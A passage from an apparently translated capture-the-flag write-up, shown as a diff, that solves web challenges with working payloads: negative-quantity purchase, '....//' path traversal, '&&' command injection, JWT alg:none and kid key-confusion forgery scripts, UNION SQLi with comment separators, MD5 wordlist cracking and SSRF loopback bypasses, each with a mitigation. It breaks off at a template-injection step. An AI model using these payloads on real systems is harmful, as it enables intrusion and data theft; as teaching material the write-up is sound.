+<p>The <strong>dishonest</strong> way: the HTML limits the quantity to a minimum of 1, but the server doesn’t revalidate it. If I “buy” a <strong>negative</strong> quantity of a cheap product, the total is negative and it <strong>adds</strong> to my balance (like a refund for something I never bought). With enough balance, I buy the flag.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># 1) "Buy" -100 mugs: the negative total inflates the balance.</span>
+curl <span class="nt">-s</span> <span class="nt">-L</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">-c</span> cookies.txt <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"producto=taza"</span> <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"cantidad=-100"</span>
+
+<span class="c"># 2) Now buy the flag.</span>
+curl <span class="nt">-s</span> <span class="nt">-L</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">-b</span> cookies.txt <span class="nt">-c</span> cookies.txt <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"producto=flag"</span> <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"cantidad=1"</span> | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<h3 id="s-flag-6">Flag</h3>
+
+<pre><code class="language-text">BitBastion{c4nt1d4d_n3g4t1v4_3s_pl4t4}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> validate <strong>on the server</strong> (quantity &gt; 0, price from the database, not from the form). Validation in the browser is cosmetic; you bypass it with <code>curl</code> or Burp.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-08--documentos-documents-150-pts">08 — Documentos (Documents) (150 pts)</h2>
+
+<blockquote>
+  <p><em>The restricted documents are in another folder, and the programmer assures us that their filter keeps anyone from reaching them.</em></p>
+</blockquote>
+
+<p>A <strong>path traversal</strong>: the server opens <code>documentos/&lt;file&gt;</code> and, to prevent <code>../</code>, applies a filter that <strong>removes <code>../</code> only once</strong>, without repeating. That filter is naive: if I put <code>../</code> <em>inside</em> <code>....//</code>, removing the central <code>../</code> leaves… <code>../</code>.</p>
+
+<pre><code class="language-text">Input:          ....//
+Removes "../":  .. + / /   -&gt;  "../"   (reappears after the filtering)
+</code></pre>
+
+<p>By using <code>....//</code> I go up a directory and reach <code>privado/flag.txt</code>:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/ver"</span> <span class="nt">--data-urlencode</span> <span class="s2">"archivo=....//privado/flag.txt"</span> <span class="nt">-G</span>
+<span class="c"># (-G sends the data as a query string: ?archivo=....//privado/flag.txt)</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-7">Flag</h3>
+
+<pre><code class="language-text">BitBastion{p4th_tr4v3rs4l_y_f1ltr0_t0nt0}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> don’t “clean” paths with replacements. Resolve the absolute path (<code>os.path.realpath</code>) and check that it <strong>is still inside</strong> the allowed directory (<code>ruta.startswith(base)</code>). Better yet: serve from an <strong>allowlist</strong> of names, never from a user-supplied path.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-09--diagnóstico-de-red-network-diagnostics-150-pts">09 — Diagnóstico de red (Network Diagnostics) (150 pts)</h2>
+
+<blockquote>
+  <p><em>An internal tool to ping a machine. It only pings… right?</em></p>
+</blockquote>
+
+<p>The server builds a shell command with your input, something like <code>ping -c 1 &lt;host&gt;</code>. That is <strong>command injection</strong>. The filter blocks <code>;</code>, but that isn’t the only way to chain commands in a shell: <code>&amp;&amp;</code> (runs the second one if the first succeeds), <code>||</code>, <code>|</code>, or <code>$(...)</code> are still available.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># host = "127.0.0.1 &amp;&amp; cat boveda/flag.txt"</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">--data-urlencode</span> <span class="s2">"host=127.0.0.1 &amp;&amp; cat boveda/flag.txt"</span> | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<p>The command executed on the server becomes:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ping <span class="nt">-c</span> 1 127.0.0.1 <span class="o">&amp;&amp;</span> <span class="nb">cat </span>boveda/flag.txt
+</code></pre></div></div>
+
+<h3 id="s-flag-8">Flag</h3>
+
+<pre><code class="language-text">BitBastion{1ny3cc10n_d3_c0m4nd0s}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> don’t pass input to a shell. Use APIs that don’t invoke one (<code>subprocess.run(["ping", "-c", "1", host], shell=False)</code>) and validate <code>host</code> against a strict allowlist (IP/hostname). A character <em>deny-list</em> always falls short.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-10--pase-digital-digital-pass-150-pts">10 — Pase digital (Digital Pass) (150 pts)</h2>
+
+<blockquote>
+  <p><em>Each member enters with a digitally signed pass. Your pass is a visitor’s, and the room only opens for the board.</em></p>
+</blockquote>
+
+<p>The pass is a <strong>JWT</strong>: three base64url parts separated by dots (<code>header.payload.signature</code>). The header declares the signing algorithm. The vulnerability is the classic <strong><code>alg: none</code></strong>: if the server accepts that value, it doesn’t verify any signature, so I can forge whatever payload I want (role <code>directiva</code>, the board) and leave the signature empty.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">base64</span>
+<span class="kn">import</span> <span class="n">json</span>
+<span class="kn">import</span> <span class="n">requests</span>
+
+<span class="n">url</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8010/</span><span class="sh">"</span>   <span class="c1"># &lt;-- change this to the URL of your deployment
+</span>
+<span class="k">def</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">d</span><span class="p">):</span>
+    <span class="c1"># base64url WITHOUT '=' padding, as the JWT format requires.
+</span>    <span class="k">return</span> <span class="n">base64</span><span class="p">.</span><span class="nf">urlsafe_b64encode</span><span class="p">(</span><span class="n">json</span><span class="p">.</span><span class="nf">dumps</span><span class="p">(</span><span class="n">d</span><span class="p">).</span><span class="nf">encode</span><span class="p">()).</span><span class="nf">decode</span><span class="p">().</span><span class="nf">rstrip</span><span class="p">(</span><span class="sh">"</span><span class="s">=</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="n">cabecera</span> <span class="o">=</span> <span class="p">{</span><span class="sh">"</span><span class="s">alg</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">none</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">typ</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">JWT</span><span class="sh">"</span><span class="p">}</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="p">{</span><span class="sh">"</span><span class="s">socio</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">yo</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">rol</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">directiva</span><span class="sh">"</span><span class="p">}</span>
+
+<span class="c1"># Token with an empty signature: header.payload.  (note the trailing dot, no signature)
+</span><span class="n">token</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">cabecera</span><span class="p">)</span> <span class="o">+</span> <span class="sh">"</span><span class="s">.</span><span class="sh">"</span> <span class="o">+</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span> <span class="o">+</span> <span class="sh">"</span><span class="s">.</span><span class="sh">"</span>
+
+<span class="n">r</span> <span class="o">=</span> <span class="n">requests</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">cookies</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">pase</span><span class="sh">"</span><span class="p">:</span> <span class="n">token</span><span class="p">})</span>
+<span class="nf">print</span><span class="p">([</span><span class="n">l</span> <span class="k">for</span> <span class="n">l</span> <span class="ow">in</span> <span class="n">r</span><span class="p">.</span><span class="n">text</span><span class="p">.</span><span class="nf">splitlines</span><span class="p">()</span> <span class="k">if</span> <span class="sh">"</span><span class="s">BitBastion{</span><span class="sh">"</span> <span class="ow">in</span> <span class="n">l</span><span class="p">])</span>
+</code></pre></div></div>
+
+<p>Equivalent with <code>curl</code> (token already built):</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">--cookie</span> <span class="s2">"pase=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzb2NpbyI6InlvIiwicm9sIjoiZGlyZWN0aXZhIn0."</span> | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<h3 id="s-flag-9">Flag</h3>
+
+<pre><code class="language-text">BitBastion{jwt_4lg_n0n3_s1n_f1rm4}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> fix the expected algorithm when verifying (<code>jwt.decode(token, clave, algorithms=["HS256"])</code>) and <strong>reject <code>none</code></strong>. Never let the token choose how it is validated.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-11--la-fortaleza-the-fortress-300-pts">11 — La Fortaleza (The Fortress) (300 pts)</h2>
+
+<blockquote>
+  <p><em>The hardest challenge of the CTF. It’s not one vulnerability: it’s several, one after another. Each wall opens with what you get from the previous one; none of them gives you the flag on its own.</em></p>
+</blockquote>
+
+<p>This is the flagship challenge. A <strong>single flag</strong> at the end of <strong>six chained walls</strong>, and each one reuses, in combination, a technique that already appeared on its own in another challenge of the CTF:</p>
+
+<pre><code class="language-text">Wall 1  Reconnaissance
+Wall 2  UNION-based SQL injection, with comments instead of spaces       (cf. 04-login)
+Wall 3  Cracking a weak MD5 hash with a wordlist                         (cf. misc/02-zip)
+Wall 4  JWT with 'kid' vulnerable to path traversal → key confusion      (cf. 08 + 10)
+Wall 5  SSRF bypassing a loopback filter                                 (new)
+Wall 6  SSTI in a mini template interpreter, with a word filter          (new)
+</code></pre>
+
+<p>The flag only appears after getting through all six. Let’s take them one by one.</p>
+
+<h3 id="s-wall-1--reconnaissance">Wall 1 — Reconnaissance</h3>
+
+<p>The first hint (20 pts) says: <em>look at what the page gives away without being asked: source code, error messages, file names</em>. Exploring <code>/fortaleza/</code> reveals the endpoints:</p>
+
+<ul>
+  <li><code>/fortaleza/tablon?q=</code> — a search box on the notice board (entry point for the SQLi).</li>
+  <li><code>/fortaleza/acceso</code> — guard login (username + password).</li>
+  <li><code>/fortaleza/mensajero</code> — a tool (the Messenger) that only <strong>captains</strong> can use.</li>
+  <li><code>/fortaleza/publico/estandarte.txt</code> — a public file (important for wall 4).</li>
+</ul>
+
+<h3 id="s-wall-2--union-sqli-with-inline-comments">Wall 2 — UNION SQLi with inline comments</h3>
+
+<p>The search box builds the query by concatenating your input, with a word filter:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1"># fortaleza_basedatos.py (server side)
+</span><span class="n">FILTRO</span> <span class="o">=</span> <span class="n">re</span><span class="p">.</span><span class="nf">compile</span><span class="p">(</span><span class="sa">r</span><span class="sh">"</span><span class="s">union\s+select|drop\s+table|;</span><span class="sh">"</span><span class="p">,</span> <span class="n">re</span><span class="p">.</span><span class="n">I</span><span class="p">)</span>   <span class="c1"># blocks the "textbook" form
+</span>
+<span class="k">def</span> <span class="nf">buscar</span><span class="p">(</span><span class="n">q</span><span class="p">):</span>
+    <span class="k">if</span> <span class="n">FILTRO</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="n">q</span><span class="p">):</span>
+        <span class="k">return</span> <span class="p">[],</span> <span class="bp">True</span>
+    <span class="n">consulta</span> <span class="o">=</span> <span class="sa">f</span><span class="sh">"</span><span class="s">SELECT titulo, cuerpo FROM anuncios WHERE titulo LIKE </span><span class="sh">'</span><span class="s">%</span><span class="si">{</span><span class="n">q</span><span class="si">}</span><span class="s">%</span><span class="sh">'</span><span class="s"> OR cuerpo LIKE </span><span class="sh">'</span><span class="s">%</span><span class="si">{</span><span class="n">q</span><span class="si">}</span><span class="s">%</span><span class="sh">'"</span>
+    <span class="k">return</span> <span class="nf">conexion</span><span class="p">().</span><span class="nf">execute</span><span class="p">(</span><span class="n">consulta</span><span class="p">).</span><span class="nf">fetchall</span><span class="p">(),</span> <span class="bp">False</span>
+</code></pre></div></div>
+
+<p>There is also a <strong>SQLite authorizer</strong> that leaves the connection read-only (same as in <em>Login</em>), so it isn’t possible to write or call dangerous functions. The goal is to read the table <code>miembros (usuario, clave_md5)</code> with a <strong>UNION SELECT</strong>.</p>
+
+<p>The filter blocks <code>union\s+select</code> (with spaces). But SQL doesn’t require the separators to be spaces: an <strong>inline comment <code>/**/</code></strong> works as a separator and isn’t a space, so <code>UNION/**/SELECT</code> gets past the regex. The payload:</p>
+
+<div class="language-sql highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">zz</span><span class="o">%</span><span class="s1">'/**/UNION/**/SELECT/**/usuario,clave_md5/**/FROM/**/miembros--
+</span></code></pre></div></div>
+
+<p>The resulting query closes the <code>LIKE</code> and adds our row:</p>
+
+<div class="language-sql highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">SELECT</span> <span class="n">titulo</span><span class="p">,</span> <span class="n">cuerpo</span> <span class="k">FROM</span> <span class="n">anuncios</span>
+<span class="k">WHERE</span> <span class="n">titulo</span> <span class="k">LIKE</span> <span class="s1">'%zz%'</span><span class="cm">/**/</span><span class="k">UNION</span><span class="cm">/**/</span><span class="k">SELECT</span><span class="cm">/**/</span><span class="n">usuario</span><span class="p">,</span><span class="n">clave_md5</span><span class="cm">/**/</span><span class="k">FROM</span><span class="cm">/**/</span><span class="n">miembros</span><span class="c1">--%' ...</span>
+</code></pre></div></div>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="nt">-G</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/tablon"</span> <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"q=zz%'/**/UNION/**/SELECT/**/usuario,clave_md5/**/FROM/**/miembros--"</span>
+<span class="c"># ... centinela  -&gt;  5f4dcc3b5aa765d61d8327deb882cf99 (an MD5 of 32 hex digits)</span>
+</code></pre></div></div>
+
+<p>We get the user <strong><code>centinela</code></strong> and their <strong>MD5 hash</strong>.</p>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> parameterized queries (no concatenation), and never trust a word <em>deny-list</em>: <code>/**/</code>, mixed case, encodings… there is always another way to write it.</p>
+</blockquote>
+
+<h3 id="s-wall-3--cracking-the-md5-hash">Wall 3 — Cracking the MD5 hash</h3>
+
+<p>MD5 is fast and unsalted: the hash of a weak password falls to a wordlist (as in <em>Caja fuerte</em>). The password for <code>centinela</code> is <code>trustno1</code>, which is in every wordlist.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">hashlib</span>
+
+<span class="n">md5_centinela</span> <span class="o">=</span> <span class="sh">"</span><span class="s">&lt;the hash from wall 2&gt;</span><span class="sh">"</span>
+<span class="n">diccionario</span> <span class="o">=</span> <span class="p">[</span><span class="sh">"</span><span class="s">123456</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">password</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">qwerty123</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">dragon</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">princess</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">trustno1</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">superman1</span><span class="sh">"</span><span class="p">]</span>
+
+<span class="n">clave</span> <span class="o">=</span> <span class="bp">None</span>
+<span class="k">for</span> <span class="n">candidata</span> <span class="ow">in</span> <span class="n">diccionario</span><span class="p">:</span>
+    <span class="k">if</span> <span class="n">hashlib</span><span class="p">.</span><span class="nf">md5</span><span class="p">(</span><span class="n">candidata</span><span class="p">.</span><span class="nf">encode</span><span class="p">()).</span><span class="nf">hexdigest</span><span class="p">()</span> <span class="o">==</span> <span class="n">md5_centinela</span><span class="p">:</span>
+        <span class="n">clave</span> <span class="o">=</span> <span class="n">candidata</span>
+        <span class="k">break</span>
+<span class="nf">print</span><span class="p">(</span><span class="n">clave</span><span class="p">)</span>   <span class="c1"># trustno1
+</span></code></pre></div></div>
+
+<p>With <code>usuario=centinela</code> and <code>clave=trustno1</code> we log in at <code>/fortaleza/acceso</code> and receive a <strong>pass</strong> (a JWT in the <code>fortaleza</code> cookie). But its rank is <code>centinela</code>, <strong>not</strong> <code>capitan</code>: we still can’t use the Messenger.</p>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> never use MD5/SHA for passwords. Use salted bcrypt/scrypt/Argon2.</p>
+</blockquote>
+
+<h3 id="s-wall-4--jwt-with-kid--path-traversal-key-confusion">Wall 4 — JWT with <code>kid</code> + path traversal (key confusion)</h3>
+
+<p>The pass is a custom JWT, but with a twist: the header carries a <strong><code>kid</code></strong> (key id) that says <strong>which file</strong> to take the signing key from. The server resolves that path but <strong>doesn’t check that it stays inside the keys folder</strong>: the same oversight as the path traversal in <em>Documentos</em>.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1"># fortaleza_acceso.py (server side)
+</span><span class="n">CARPETA_LLAVES</span> <span class="o">=</span> <span class="sh">"</span><span class="s">/fortaleza/llaves</span><span class="sh">"</span>
+<span class="n">ARCHIVOS</span> <span class="o">=</span> <span class="p">{</span>
+    <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">CARPETA_LLAVES</span><span class="si">}</span><span class="s">/guardia.key</span><span class="sh">"</span><span class="p">:</span> <span class="n">SECRETO_REAL</span><span class="p">,</span>                 <span class="c1"># secret
+</span>    <span class="sh">"</span><span class="s">/fortaleza/publico/estandarte.txt</span><span class="sh">"</span><span class="p">:</span> <span class="sa">b</span><span class="sh">"</span><span class="s">*** BASTION DEL CLUB ***</span><span class="se">\n</span><span class="s">...</span><span class="sh">"</span><span class="p">,</span>   <span class="c1"># public!
+</span><span class="p">}</span>
+
+<span class="k">def</span> <span class="nf">leer_pase</span><span class="p">(</span><span class="n">token</span><span class="p">):</span>
+    <span class="n">cab64</span><span class="p">,</span> <span class="n">cuerpo64</span><span class="p">,</span> <span class="n">firma</span> <span class="o">=</span> <span class="n">token</span><span class="p">.</span><span class="nf">split</span><span class="p">(</span><span class="sh">"</span><span class="s">.</span><span class="sh">"</span><span class="p">)</span>
+    <span class="n">cabecera</span> <span class="o">=</span> <span class="n">json</span><span class="p">.</span><span class="nf">loads</span><span class="p">(</span><span class="nf">des_b64</span><span class="p">(</span><span class="n">cab64</span><span class="p">))</span>
+    <span class="k">if</span> <span class="n">cabecera</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="sh">"</span><span class="s">alg</span><span class="sh">"</span><span class="p">)</span> <span class="o">!=</span> <span class="sh">"</span><span class="s">HS256</span><span class="sh">"</span><span class="p">:</span>
+        <span class="k">return</span> <span class="bp">None</span>
+    <span class="n">kid</span> <span class="o">=</span> <span class="nf">str</span><span class="p">(</span><span class="n">cabecera</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="sh">"</span><span class="s">kid</span><span class="sh">"</span><span class="p">,</span> <span class="sh">""</span><span class="p">))[:</span><span class="mi">200</span><span class="p">]</span>
+    <span class="c1"># BUG: normalizes the path but NEVER requires it to stay under CARPETA_LLAVES
+</span>    <span class="n">ruta</span> <span class="o">=</span> <span class="n">posixpath</span><span class="p">.</span><span class="nf">normpath</span><span class="p">(</span><span class="n">posixpath</span><span class="p">.</span><span class="nf">join</span><span class="p">(</span><span class="n">CARPETA_LLAVES</span><span class="p">,</span> <span class="n">kid</span><span class="p">))</span>
+    <span class="n">llave</span> <span class="o">=</span> <span class="n">ARCHIVOS</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="n">ruta</span><span class="p">)</span>
+    <span class="bp">...</span>
+    <span class="n">esperada</span> <span class="o">=</span> <span class="nf">b64</span><span class="p">(</span><span class="n">hmac</span><span class="p">.</span><span class="nf">new</span><span class="p">(</span><span class="n">llave</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">cab64</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">cuerpo64</span><span class="si">}</span><span class="sh">"</span><span class="p">.</span><span class="nf">encode</span><span class="p">(),</span> <span class="n">hashlib</span><span class="p">.</span><span class="n">sha256</span><span class="p">).</span><span class="nf">digest</span><span class="p">())</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">hmac</span><span class="p">.</span><span class="nf">compare_digest</span><span class="p">(</span><span class="n">firma</span><span class="p">,</span> <span class="n">esperada</span><span class="p">):</span>
+        <span class="k">return</span> <span class="bp">None</span>
+    <span class="bp">...</span>
+</code></pre></div></div>
+
+<p>The idea: point <code>kid</code> to a file <strong>whose content I know</strong>. With <code>kid = "../publico/estandarte.txt"</code>, the path resolves to <code>/fortaleza/publico/estandarte.txt</code> (it leaves the keys folder). Since that file is <strong>public</strong>, I can download it, use its bytes as the HMAC key and <strong>sign a pass myself</strong> with <code>rango: capitan</code>. The server will check the signature against those same public bytes and accept it. This is <strong>key confusion</strong>: the token chooses which key validates it, and I control that key.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">base64</span><span class="p">,</span> <span class="n">hashlib</span><span class="p">,</span> <span class="n">hmac</span><span class="p">,</span> <span class="n">json</span>
+<span class="kn">import</span> <span class="n">requests</span>
+
+<span class="n">base</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8011/fortaleza/</span><span class="sh">"</span>   <span class="c1"># &lt;-- change this to the URL of your deployment
+</span><span class="n">s</span> <span class="o">=</span> <span class="n">requests</span><span class="p">.</span><span class="nc">Session</span><span class="p">()</span>
+<span class="c1"># (we already logged in as centinela at wall 3 with this session)
+</span>
+<span class="k">def</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">d</span><span class="p">):</span>
+    <span class="k">if</span> <span class="nf">isinstance</span><span class="p">(</span><span class="n">d</span><span class="p">,</span> <span class="nb">bytes</span><span class="p">):</span>
+        <span class="n">raw</span> <span class="o">=</span> <span class="n">d</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="n">raw</span> <span class="o">=</span> <span class="n">json</span><span class="p">.</span><span class="nf">dumps</span><span class="p">(</span><span class="n">d</span><span class="p">,</span> <span class="n">separators</span><span class="o">=</span><span class="p">(</span><span class="sh">"</span><span class="s">,</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">:</span><span class="sh">"</span><span class="p">)).</span><span class="nf">encode</span><span class="p">()</span>
+    <span class="k">return</span> <span class="n">base64</span><span class="p">.</span><span class="nf">urlsafe_b64encode</span><span class="p">(</span><span class="n">raw</span><span class="p">).</span><span class="nf">decode</span><span class="p">().</span><span class="nf">rstrip</span><span class="p">(</span><span class="sh">"</span><span class="s">=</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="c1"># 1) Download the public file we will use as the "key".
+</span><span class="n">estandarte</span> <span class="o">=</span> <span class="n">s</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">publico/estandarte.txt</span><span class="sh">"</span><span class="p">).</span><span class="n">content</span>
+
+<span class="c1"># 2) Forge the pass: kid leaves the keys folder towards the public file.
+</span><span class="n">cabecera</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">({</span><span class="sh">"</span><span class="s">alg</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">HS256</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">kid</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">../publico/estandarte.txt</span><span class="sh">"</span><span class="p">})</span>
+<span class="n">cuerpo</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">({</span><span class="sh">"</span><span class="s">usuario</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">yo</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">rango</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">capitan</span><span class="sh">"</span><span class="p">})</span>
+<span class="n">firma</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">hmac</span><span class="p">.</span><span class="nf">new</span><span class="p">(</span><span class="n">estandarte</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">cabecera</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">cuerpo</span><span class="si">}</span><span class="sh">"</span><span class="p">.</span><span class="nf">encode</span><span class="p">(),</span> <span class="n">hashlib</span><span class="p">.</span><span class="n">sha256</span><span class="p">).</span><span class="nf">digest</span><span class="p">())</span>
+
+<span class="c1"># 3) Install the forged pass in the 'fortaleza' cookie.
+</span><span class="n">s</span><span class="p">.</span><span class="n">cookies</span><span class="p">.</span><span class="nf">clear</span><span class="p">()</span>   <span class="c1"># drop the login cookie: otherwise the server would read that one and not ours
+</span><span class="n">s</span><span class="p">.</span><span class="n">cookies</span><span class="p">.</span><span class="nf">set</span><span class="p">(</span><span class="sh">"</span><span class="s">fortaleza</span><span class="sh">"</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">cabecera</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">cuerpo</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">firma</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+</code></pre></div></div>
+
+<p>We are now <strong>captain</strong>: the Messenger lets us through.</p>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> after resolving <code>kid</code>, require the path to stay under the allowed folder (<code>realpath</code> + <code>startswith</code>), or better, don’t let the token choose the key: use a <em>key id</em> against a <strong>closed set</strong> of server keys.</p>
+</blockquote>
+
+<h3 id="s-wall-5--ssrf-bypassing-the-loopback-filter">Wall 5 — SSRF bypassing the loopback filter</h3>
+
+<p>The Messenger forwards a request to an <strong>internal</strong> service that lives at <code>127.0.0.1:9000</code>. A filter blocks the two obvious forms of loopback, but the layer below understands <strong>many more</strong>:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1"># fortaleza_mensajero.py (server side)
+</span><span class="n">BLOQUEADOS</span> <span class="o">=</span> <span class="n">re</span><span class="p">.</span><span class="nf">compile</span><span class="p">(</span><span class="sa">r</span><span class="sh">"</span><span class="s">localhost|127\.0\.0\.1</span><span class="sh">"</span><span class="p">,</span> <span class="n">re</span><span class="p">.</span><span class="n">I</span><span class="p">)</span>   <span class="c1"># only the two "textbook" forms
+</span>
+<span class="k">def</span> <span class="nf">enviar</span><span class="p">(</span><span class="n">url</span><span class="p">):</span>
+    <span class="k">if</span> <span class="n">BLOQUEADOS</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="n">url</span><span class="p">):</span>
+        <span class="k">return</span> <span class="sh">"</span><span class="s">Destino no permitido ...</span><span class="sh">"</span><span class="p">,</span> <span class="bp">False</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="nf">urlparse</span><span class="p">(</span><span class="n">url</span><span class="p">)</span>
+    <span class="bp">...</span>
+    <span class="c1"># es_loopback() recognizes 127.1, decimal, hex, octal, ::1, etc.
+</span>    <span class="k">if</span> <span class="ow">not</span> <span class="nf">es_loopback</span><span class="p">(</span><span class="n">p</span><span class="p">.</span><span class="n">hostname</span><span class="p">)</span> <span class="ow">or</span> <span class="p">(</span><span class="n">p</span><span class="p">.</span><span class="n">port</span> <span class="ow">or</span> <span class="mi">80</span><span class="p">)</span> <span class="o">!=</span> <span class="mi">9000</span><span class="p">:</span>
+        <span class="k">return</span> <span class="sh">"</span><span class="s">... fuera de la red interna.</span><span class="sh">"</span><span class="p">,</span> <span class="bp">False</span>
+    <span class="bp">...</span>
+</code></pre></div></div>
+
+<p>The mismatch is the vulnerability: the filter looks at the literal text <code>127.0.0.1</code>, but <code>es_loopback()</code> expands abbreviated forms. <code>127.1</code> does <strong>not</strong> match the regex, but it expands to <code>127.0.0.1</code> (the <code>inet_aton</code> rule: the last chunk absorbs the missing bits). So <code>http://127.1:9000/</code> passes the filter <strong>and</strong> reaches the internal service. Other forms that work: <code>http://0x7f.0.0.1:9000/</code>, <code>http://2130706433:9000/</code> (decimal), <code>http://[::1]:9000/</code>.</p>
+
+<h3 id="s-wall-6--ssti-in-the-mini-interpreter-splitting-words-to-beat-the-filter">Wall 6 — SSTI in the mini interpreter, splitting words to beat the filter</h3>
+
+<p>The internal service (<code>/sello</code>) treats the <code>nombre</code> parameter as a <strong>template</strong>: if it comes wrapped in <code>{{ }}</code>, it evaluates the expression inside with its own mini interpreter (similar to Jinja2 but closed: only integers, strings, <code>+ - * /</code> and a <code>self</code> object that can be navigated with <code>.</code> and <code>[]</code>).</p>
+
